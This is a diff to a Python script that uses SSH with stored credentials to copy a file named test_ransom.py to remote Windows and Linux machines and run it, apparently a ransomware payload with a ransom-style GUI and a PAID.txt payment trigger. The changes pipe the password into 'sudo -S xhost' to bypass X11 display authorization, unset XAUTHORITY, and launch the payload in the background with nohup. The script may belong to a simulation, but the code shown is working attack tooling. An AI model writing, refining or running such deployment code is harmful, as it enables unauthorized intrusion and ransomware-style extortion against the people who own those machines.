@@ -25,12 +25,12 @@ def deploy_windows():
         print("[-] SCP to Windows failed. Check credentials/connectivity.")
         sys.exit(1)
 
-    # Clean up any old PAID.txt file before starting
+    # Clean up any old PAID.txt file before starting to prevent instant triggers
     print("[*] Clearing old PAID.txt file if it exists...")
     try:
         clean_ssh = paramiko.SSHClient()
         clean_ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-        clean_ssh.connect(TARGET_WIN, username=USERNAME, password=PASSWORD)
+        clean_ssh.connect(TARGET_WIN, username=USERNAME, password=PASSWORD, timeout=10)
         clean_ssh.exec_command('del C:\\Windows\\Temp\\PAID.txt')
         clean_ssh.close()
     except Exception:
@@ -102,11 +102,14 @@ root.mainloop()
         ssh.exec_command("chmod +x /tmp/test_ransom.py")
         sftp.close()
 
-        print("[*] Bypassing X11 authorization using active session user...")
+        print("[*] Bypassing X11 authorization via xhost...")
+        # Use sudo xhost to grant CEO permission to draw on the active screen
+        ssh.exec_command(f"echo '{PASSWORD}' | sudo -S xhost +local:{USERNAME}")
+        time.sleep(1) # Give it a second to apply
+
         exec_cmd = (
-            f"PHYSICAL_USER=$(loginctl list-sessions --no-legend | grep 'seat0' | awk '{{print $3}}' | head -n 1); "
             f"export DISPLAY=:0; "
-            f"export XAUTHORITY=/home/$PHYSICAL_USER/.Xauthority; "
+            f"unset XAUTHORITY; "
             f"nohup python3 /tmp/test_ransom.py > /tmp/gui_out.log 2>&1 &"
         )
         
